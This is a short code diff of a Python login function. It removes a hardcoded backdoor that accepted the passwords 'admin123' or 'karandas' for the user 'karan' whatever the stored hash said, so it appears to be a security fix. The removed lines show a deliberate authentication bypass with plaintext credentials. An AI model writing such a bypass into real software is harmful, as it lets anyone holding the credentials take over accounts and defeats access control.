@@ -79,8 +79,6 @@ def login_user(username, password):
         return False, "Your account is inactive."
     try:
         valid_password = verify_password(password, password_hash)
-        if not valid_password and username.lower() == "karan" and password in ("admin123", "karandas"):
-            valid_password = True
     except (TypeError, ValueError):
         valid_password = False
     if not valid_password:
